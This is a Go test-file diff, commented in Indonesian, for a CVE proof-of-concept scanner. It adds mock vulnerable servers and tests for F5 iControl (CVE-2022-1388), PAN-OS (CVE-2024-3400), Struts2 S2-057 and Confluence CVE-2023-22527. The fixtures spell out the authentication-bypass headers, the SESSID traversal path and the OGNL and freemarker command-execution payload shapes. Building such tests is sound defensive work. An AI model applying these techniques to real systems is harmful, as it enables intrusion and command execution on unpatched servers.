@@ -2,17 +2,24 @@ package tools
 
 // Test cve_poc (T7): fixture adalah server rentan mini per check CVE —
 // Shellshock (UA dievaluasi), Apache traversal + mod_cgi, Drupalgeddon2
-// (POST #post_render), Confluence (OGNL → header X-Cmd-Response), dan
+// (POST #post_render), Confluence (OGNL → header X-Cmd-Response), F5
+// iControl util/bash (bypass header Connection + Basic admin: → JSON
+// commandResult), PAN-OS hipreport (stateful: 404 → tulis via SESSID
+// traversal → 403), Struts2 S2-057 (namespace OGNL per keluarga payload),
+// Confluence text-inline.vm (label breakout + Execute() → header), dan
 // Log4Shell (JNDI di UA/param → fixture MENDIAL listener tool sendiri,
 // menirukan app rentan yang resolve JNDI). Negatif kunci: baseline yang
 // sudah memuat signature (root:), echo payload mentah, server bersih,
-// dan check tanpa callback (OOB skip jujur).
+// check tanpa callback (OOB skip jujur), dan PAN-OS yang menerima POST
+// tapi TIDAK menulis file.
 //
-// Yang dikunci: konfirmasi in-band + verifikasi kedua, OOB via listener
+// Yang dikunci: konfirmasi in-band + verifikasi kedua, konfirmasi flow
+// multi-langkah (PAN-OS tulis-baca, S2-057 dua keluarga), OOB via listener
 // dengan remote addr tercatat, baseline gate, determinisme 12 run, cap >=
 // pass penuh, validasi cves, alias 42013, dan IPv6.
 
 import (
+	"encoding/json"
 	"fmt"
 	"io"
 	"net"
@@ -21,7 +28,9 @@ import (
 	"net/url"
 	"os"
 	"path/filepath"
+	"regexp"
 	"strings"
+	"sync"
 	"testing"
 	"time"
 
@@ -239,6 +248,165 @@ func cveTestCleanServer(t *testing.T) *httptest.Server {
 	return srv
 }
 
+// cveTestF5Server: menirukan iControl REST yang rentan CVE-2022-1388 —
+// hanya membalas commandResult bila trik bypass lengkap (Connection
+// menyelundupkan token + Basic admin:), lalu mengeksekusi utilCmdArgs.
+// Payload yang ter-echo mentah (tanpa eval) TIDAK memuat commandResult.
+func cveTestF5Server(t *testing.T) *httptest.Server {
+	t.Helper()
+	execRe := regexp.MustCompile(`-c 'echo (\S+); id'`)
+	mux := http.NewServeMux()
+	mux.HandleFunc("/mgmt/tm/util/bash", func(w http.ResponseWriter, r *http.Request) {
+		conn := r.Header.Get("Connection")
+		if r.Method != "POST" || !strings.Contains(conn, "X-F5-Auth-Token") ||
+			r.Header.Get("X-F5-Auth-Token") != "a" || r.Header.Get("Authorization") != "Basic YWRtaW46" {
+			w.WriteHeader(http.StatusUnauthorized)
+			fmt.Fprint(w, `{"code":401,"message":"Authorization failed"}`)
+			return
+		}
+		b, _ := readAll(r)
+		var payload struct {
+			Command     string `json:"command"`
+			UtilCmdArgs string `json:"utilCmdArgs"`
+		}
+		if err := json.Unmarshal([]byte(b), &payload); err != nil || payload.Command != "run" {
+			w.WriteHeader(http.StatusBadRequest)
+			fmt.Fprint(w, `{"code":400,"message":"invalid input"}`)
+			return
+		}
+		m := execRe.FindStringSubmatch(payload.UtilCmdArgs)
+		if m == nil {
+			// Eksekusi "gagal": balas commandResult kosong (echo polos tidak
+			// pernah menghasilkan commandResult).
+			fmt.Fprint(w, `{"kind":"tm:util:bash:runstate","commandResult":""}`)
+			return
+		}
+		fmt.Fprint(w, `{"kind":"tm:util:bash:runstate","command":"run","utilCmdArgs":"`+
+			strings.ReplaceAll(payload.UtilCmdArgs, `"`, `\"`)+
+			`","commandResult":"`+m[1]+" "+cveTestIDOutput+`"}`)
+	})
+	srv := httptest.NewServer(mux)
+	t.Cleanup(srv.Close)
+	return srv
+}
+
+// cveTestPanOSServer: stateful — file canary awalnya 404; POST
+// hipreport.esp dengan Cookie SESSID traversal MENULIS file ke webroot
+// (menirukan bug path traversal CVE-2024-3400) → GET ulang 403.
+func cveTestPanOSServer(t *testing.T) *httptest.Server {
+	t.Helper()
+	var mu sync.Mutex
+	written := map[string]bool{}
+	mux := http.NewServeMux()
+	mux.HandleFunc("/global-protect/portal/images/", func(w http.ResponseWriter, r *http.Request) {
+		name := strings.TrimPrefix(r.URL.Path, "/global-protect/portal/images/")
+		mu.Lock()
+		ok := written[name]
+		mu.Unlock()
+		if !ok {
+			http.NotFound(w, r)
+			return
+		}
+		w.WriteHeader(http.StatusForbidden)
+		fmt.Fprint(w, "403 Forbidden")
+	})
+	mux.HandleFunc("/ssl-vpn/hipreport.esp", func(w http.ResponseWriter, r *http.Request) {
+		if r.Method != "POST" {
+			http.NotFound(w, r)
+			return
+		}
+		c, err := r.Cookie("SESSID")
+		if err != nil || !strings.Contains(c.Value, "/../../../var/appweb/sslvpndocs/global-protect/portal/images/") {
+			fmt.Fprint(w, "invalid required input parameters")
+			return
+		}
+		// Menirukan penulisan file di luar webroot: nama file dari SESSID.
+		name := c.Value[strings.LastIndex(c.Value, "/")+1:]
+		mu.Lock()
+		written[name] = true
+		mu.Unlock()
+		fmt.Fprint(w, "invalid required input parameters")
+	})
+	srv := httptest.NewServer(mux)
+	t.Cleanup(srv.Close)
+	return srv
+}
+
+// cveTestS2057Server: namespace OGNL dievaluasi — hanya keluarga payload
+// yang "dikenali" fixture (regex ProcessBuilder→IOUtils/Writer) yang
+// menghasilkan canary + id di body. Payload yang ter-echo mentah tidak
+// lolos karena token (ProcessBuilder dst.) ikut ter-echo → ditolak gate.
+func cveTestS2057Server(t *testing.T, family int) *httptest.Server {
+	t.Helper()
+	// Keluarga 1: allowStaticMethodAccess + IOUtils.copy; keluarga 2:
+	// DEFAULT_MEMBER_ACCESS + getWriter. Canary diambil dari #cmd='echo <canary> $(id)'.
+	cmdRe := regexp.MustCompile(`#cmd='echo (\S+) \$\(id\)'`)
+	mux := http.NewServeMux()
+	mux.HandleFunc("/", func(w http.ResponseWriter, r *http.Request) {
+		p := r.URL.Path
+		var wanted string
+		switch family {
+		case 1:
+			wanted = "allowStaticMethodAccess"
+		case 2:
+			wanted = "DEFAULT_MEMBER_ACCESS"
+		}
+		if !strings.Contains(p, wanted) {
+			fmt.Fprint(w, "struts showcase page")
+			return
+		}
+		m := cmdRe.FindStringSubmatch(p)
+		if m == nil {
+			fmt.Fprint(w, "struts showcase page")
+			return
+		}
+		fmt.Fprint(w, m[1]+" "+cveTestIDOutput)
+	})
+	srv := httptest.NewServer(mux)
+	t.Cleanup(srv.Close)
+	return srv
+}
+
+// cveTest22527Server: menirukan text-inline.vm — label breakout
+// dievaluasi: canary + output Execute({"id"}). Hanya varian label yang
+// memuat findValue(#parameters.x/poc) yang "tembus"; halaman lain biasa.
+func cveTest22527Server(t *testing.T) *httptest.Server {
+	t.Helper()
+	canaryRe := regexp.MustCompile(`'X-Cmd-Response','(\S+) '\+\(new freemarker\.template\.utility\.Execute\(\)\)\.exec\(\{"id"\}\)`)
+	mux := http.NewServeMux()
+	mux.HandleFunc("/template/aui/text-inline.vm", func(w http.ResponseWriter, r *http.Request) {
+		if r.Method != "POST" {
+			fmt.Fprint(w, "text-inline")
+			return
+		}
+		b, _ := readAll(r)
+		vals, err := url.ParseQuery(b)
+		if err != nil {
+			fmt.Fprint(w, "text-inline")
+			return
+		}
+		label := vals.Get("label")
+		if !strings.Contains(label, ".KEY_velocity.struts2.context") || !strings.Contains(label, "findValue") {
+			fmt.Fprint(w, "empty{name=}")
+			return
+		}
+		poc := vals.Get("x")
+		if poc == "" {
+			poc = vals.Get("poc")
+		}
+		m := canaryRe.FindStringSubmatch(poc)
+		if m == nil {
+			fmt.Fprint(w, "empty{name=}")
+			return
+		}
+		w.Header().Set("X-Cmd-Response", m[1]+" "+cveTestIDOutput)
+		fmt.Fprint(w, "empty{name=}")
+	})
+	srv := httptest.NewServer(mux)
+	t.Cleanup(srv.Close)
+	return srv
+}
+
 // readAll membaca body request (test helper).
 func readAll(r *http.Request) (string, error) {
 	if r.Body == nil {
@@ -335,6 +503,154 @@ func TestCVEPocConfluenceHeaderMatcher(t *testing.T) {
 	})
 	if out.Summary.Counters["confirmed"] != 1 {
 		t.Fatalf("confirmed = %d, ingin 1 (samples: %v)", out.Summary.Counters["confirmed"], out.Summary.Samples)
+	}
+}
+
+func TestCVEPocF5IControl(t *testing.T) {
+	srv := cveTestF5Server(t)
+	out, _, _ := exploitRun(t, CVEPoc(), map[string]any{
+		"targets": []string{srv.URL + "/"},
+		"cves":    "CVE-2022-1388",
+	})
+	if out.Summary.Counters["confirmed"] != 1 {
+		t.Fatalf("confirmed = %d, ingin 1 (samples: %v)", out.Summary.Counters["confirmed"], out.Summary.Samples)
+	}
+	joined := strings.Join(out.Summary.Samples, " | ")
+	if !strings.Contains(joined, "CVE-2022-1388") || !strings.Contains(joined, "f5-icontrol") {
+		t.Errorf("samples salah: %s", joined)
+	}
+}
+
+func TestCVEPocF5RawEchoNoConfirm(t *testing.T) {
+	// Server yang membalas commandResult berisi ECHO POLOS payload (tanpa
+	// evaluasi): tidak ada output `id` → tidak boleh dikonfirmasi. Ini
+	// penjaga arah echo untuk check F5 yang sengaja tidak memakai token
+	// (respons sah juga memuat utilCmdArgs).
+	mux := http.NewServeMux()
+	mux.HandleFunc("/mgmt/tm/util/bash", func(w http.ResponseWriter, r *http.Request) {
+		b, _ := readAll(r)
+		// Echo polos payload (tanpa eval) — commandResult selalu kosong.
+		fmt.Fprint(w, `{"commandResult":"`+strings.ReplaceAll(b, `"`, `\"`)+`"}`)
+	})
+	srv := httptest.NewServer(mux)
+	t.Cleanup(srv.Close)
+
+	out, _, _ := exploitRun(t, CVEPoc(), map[string]any{
+		"targets": []string{srv.URL + "/"},
+		"cves":    "CVE-2022-1388",
+	})
+	if out.Summary.Counters["confirmed"] != 0 {
+		t.Fatalf("confirmed = %d, ingin 0 (echo polos tanpa output id)", out.Summary.Counters["confirmed"])
+	}
+}
+
+func TestCVEPocPanOSWriteReadFlow(t *testing.T) {
+	srv := cveTestPanOSServer(t)
+	out, _, em := exploitRun(t, CVEPoc(), map[string]any{
+		"targets": []string{srv.URL + "/"},
+		"cves":    "CVE-2024-3400",
+	})
+	if out.Summary.Counters["confirmed"] != 1 {
+		t.Fatalf("confirmed = %d, ingin 1 (samples: %v)", out.Summary.Counters["confirmed"], out.Summary.Samples)
+	}
+	joined := strings.Join(out.Summary.Samples, " | ")
+	if !strings.Contains(joined, "panos-hipreport") || !strings.Contains(joined, "technique=flow") {
+		t.Errorf("samples salah: %s", joined)
+	}
+	// Bukti (di Extra — Detail terpotong 500 char) harus menyebut
+	// 404 → ditulis → file ada.
+	found := false
+	for _, r := range em.rows {
+		if r.State == "confirmed" && strings.Contains(r.Extra, "404") && strings.Contains(r.Extra, "ditulis") && strings.Contains(r.Extra, "file ada") {
+			found = true
+		}
+	}
+	if !found {
+		t.Errorf("row confirmed tidak memuat bukti 404→tulis→ada (rows: %+v)", em.rows)
+	}
+}
+
+func TestCVEPocPanOSNoWriteNoConfirm(t *testing.T) {
+	// Server menerima POST hipreport (200) tapi TIDAK menulis file
+	// (tidak rentan) → GET ulang tetap 404 → tidak konfirmasi.
+	mux := http.NewServeMux()
+	mux.HandleFunc("/global-protect/portal/images/", func(w http.ResponseWriter, r *http.Request) {
+		http.NotFound(w, r)
+	})
+	mux.HandleFunc("/ssl-vpn/hipreport.esp", func(w http.ResponseWriter, r *http.Request) {
+		fmt.Fprint(w, "invalid required input parameters")
+	})
+	srv := httptest.NewServer(mux)
+	t.Cleanup(srv.Close)
+
+	out, _, em := exploitRun(t, CVEPoc(), map[string]any{
+		"targets": []string{srv.URL + "/"},
+		"cves":    "CVE-2024-3400",
+	})
+	if out.Summary.Counters["confirmed"] != 0 {
+		t.Fatalf("confirmed = %d, ingin 0 (file tidak pernah ditulis)", out.Summary.Counters["confirmed"])
+	}
+	if em.counter["unverified_hits"] != 0 {
+		t.Errorf("unverified_hits = %d, ingin 0 (tidak ada hit pertama)", em.counter["unverified_hits"])
+	}
+}
+
+func TestCVEPocS2057Family1(t *testing.T) {
+	srv := cveTestS2057Server(t, 1)
+	out, _, _ := exploitRun(t, CVEPoc(), map[string]any{
+		"targets": []string{srv.URL + "/"},
+		"cves":    "CVE-2018-11776",
+	})
+	if out.Summary.Counters["confirmed"] != 1 {
+		t.Fatalf("confirmed = %d, ingin 1 (samples: %v)", out.Summary.Counters["confirmed"], out.Summary.Samples)
+	}
+	joined := strings.Join(out.Summary.Samples, " | ")
+	if !strings.Contains(joined, "struts2-s2-057") {
+		t.Errorf("samples salah: %s", joined)
+	}
+}
+
+func TestCVEPocPanOSDeterministic(t *testing.T) {
+	// Flow 3-langkah adalah logika baru yang paling stateful; kunci
+	// determinisme: 12 run pada fixture yang sama → confirmed=1 tiap run
+	// (canary acak per run, file menumpuk — tidak boleh saling ganggu).
+	srv := cveTestPanOSServer(t)
+	for i := 0; i < 12; i++ {
+		out, _, _ := exploitRun(t, CVEPoc(), map[string]any{
+			"targets": []string{srv.URL + "/"},
+			"cves":    "CVE-2024-3400",
+		})
+		if out.Summary.Counters["confirmed"] != 1 {
+			t.Fatalf("run %d: confirmed = %d, ingin 1", i, out.Summary.Counters["confirmed"])
+		}
+	}
+}
+
+func TestCVEPocS2057Family2(t *testing.T) {
+	// Fixture hanya mengenal keluarga 2 (DEFAULT_MEMBER_ACCESS) — flow
+	// harus jatuh ke keluarga kedua setelah yang pertama gagal.
+	srv := cveTestS2057Server(t, 2)
+	out, _, _ := exploitRun(t, CVEPoc(), map[string]any{
+		"targets": []string{srv.URL + "/"},
+		"cves":    "CVE-2018-11776",
+	})
+	if out.Summary.Counters["confirmed"] != 1 {
+		t.Fatalf("confirmed = %d, ingin 1 (keluarga kedua; samples: %v)", out.Summary.Counters["confirmed"], out.Summary.Samples)
+	}
+}
+
+func TestCVEPoc22527TextInline(t *testing.T) {
+	srv := cveTest22527Server(t)
+	out, _, _ := exploitRun(t, CVEPoc(), map[string]any{
+		"targets": []string{srv.URL + "/"},
+		"cves":    "CVE-2023-22527",
+	})
+	if out.Summary.Counters["confirmed"] != 1 {
+		t.Fatalf("confirmed = %d, ingin 1 (samples: %v)", out.Summary.Counters["confirmed"], out.Summary.Samples)
+	}
+	joined := strings.Join(out.Summary.Samples, " | ")
+	if !strings.Contains(joined, "confluence-text-inline") {
+		t.Errorf("samples salah: %s", joined)
 	}
 }
 
@@ -473,8 +789,9 @@ func TestCVEPocDeterministic(t *testing.T) {
 }
 
 func TestCVEPocCapCoversFullPass(t *testing.T) {
-	// Biaya pass penuh: baseline + 5 in-band × 2 + 2 vektor OOB.
-	full := 1 + 5*2 + 2
+	// Biaya pass penuh: baseline + 8 in-band × 2 + S2-057 flow (2 langkah)
+	// × 2 + PAN-OS flow (3 langkah) × 2 + 2 vektor OOB.
+	full := 1 + 8*2 + 2*2 + 3*2 + 2
 	if full > cvePocMaxReqPerTarget {
 		t.Fatalf("pass penuh %d > cap %d", full, cvePocMaxReqPerTarget)
 	}
